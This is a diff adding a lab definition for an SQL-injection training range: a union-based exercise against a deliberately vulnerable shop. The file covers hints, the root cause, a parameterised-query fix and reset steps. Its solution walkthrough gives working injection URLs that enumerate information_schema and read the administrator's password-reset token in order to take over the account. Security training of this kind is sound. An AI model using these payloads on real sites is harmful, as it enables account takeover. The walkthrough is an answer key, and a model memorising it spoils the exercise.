@@ -1,0 +1,86 @@
+# UNI-04 — Take over an account using other tables
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: UNI-04
+order: 9
+title: Take over an account using other tables
+category: union
+difficulty: Intermediate
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Enumerate the schema with information_schema and steal a password-reset token.
+scenario: The review list on product pages can be filtered by star rating. The rating is concatenated into the query
+  without quotes.
+objective: 'Sign in to the shop as the user <code>administrator</code>. The administrator''s password is random
+  and never shown, but there is a pending password-reset request for that account: its token is stored in the <code>password_resets</code>
+  table (columns <code>user_id</code>, <code>token</code>, <code>expires_at</code>, <code>used_at</code>; the administrator
+  is <code>users.id = 1</code>). Recover the token, open <code>/account/reset-password?token=…</code>, choose a
+  new password and sign in.'
+application:
+  feature: reviews.filter
+  feature_name: Star-rating filter on product reviews
+  route: GET /products/{id}/reviews
+  parameter: rating (query string, numeric)
+  query_context: Unquoted integer in WHERE; five columns
+  verbose_errors: false
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator
+    in this lab instance completes the lab.
+prerequisites:
+- UNI-01 and UNI-03.
+learning_objectives:
+- Enumerate tables and columns with <code>information_schema</code>.
+- Join tables inside an injected SELECT.
+- Turn data access into account takeover.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- Filter reviews by a star rating on any product page and watch the request.
+- <code>information_schema.tables</code> lists tables; <code>table_schema = DATABASE()</code> restricts it to the
+  shop.
+- List the columns of <code>password_resets</code>, then select the token for user 1.
+solution:
+  walkthrough:
+  - text: 'On a product page click a star filter above the reviews. It loads:'
+    code: /products/1/reviews?rating=5
+  - text: 'Five columns (author, title, body, rating, date). List the tables:'
+    code: /products/1/reviews?rating=0+UNION+SELECT+table_name,NULL,NULL,NULL,NULL+FROM+information_schema.tables+WHERE+table_schema=DATABASE()--+-
+  - text: 'List the columns of password_resets:'
+    code: /products/1/reviews?rating=0+UNION+SELECT+column_name,NULL,NULL,NULL,NULL+FROM+information_schema.columns+WHERE+table_name='password_resets'--+-
+  - text: 'Read the administrator''s open reset token:'
+    code: /products/1/reviews?rating=0+UNION+SELECT+u.username,r.token,NULL,NULL,NULL+FROM+password_resets+r+JOIN+users+u+ON+u.id=r.user_id+WHERE+r.used_at+IS+NULL+AND+r.expires_at>NOW()--+-
+  - text: Open <code>/account/reset-password?token=&lt;token&gt;</code>, set a new password, then sign in as <code>administrator</code>.
+      Solved.
+source_to_sink:
+- 'Source: rating (query string, numeric) — sent to GET /products/{id}/reviews.'
+- 'Feature: Star-rating filter on product reviews.'
+- While this lab runs in vulnerable mode the shop dispatches to reviews(); otherwise the parameterised reviews()
+  runs.
+- 'Sink: the value is concatenated into the SQL text (Unquoted integer in WHERE; five columns) and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: The application builds its SQL statement by inserting rating directly into the query text, so quotes,
+  comments and keywords in the input change the statement's structure instead of being treated as data. The star
+  rating is expected to be a number but is never converted.
+remediation: 'The secure version converts the rating to an integer before binding it. Keep the SQL text fixed and
+  pass every value as a driver parameter (%s placeholders), as reviews() does. Defence in depth: a least-privilege
+  database account per application, statement timeouts and generic error pages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-UNI-04
+  vulnerable: nexamart.storefront.vulnerable.catalog.reviews
+  secure: nexamart.storefront.repositories.catalog.reviews
+regression_test: tests/test_labs.py::x_uni04
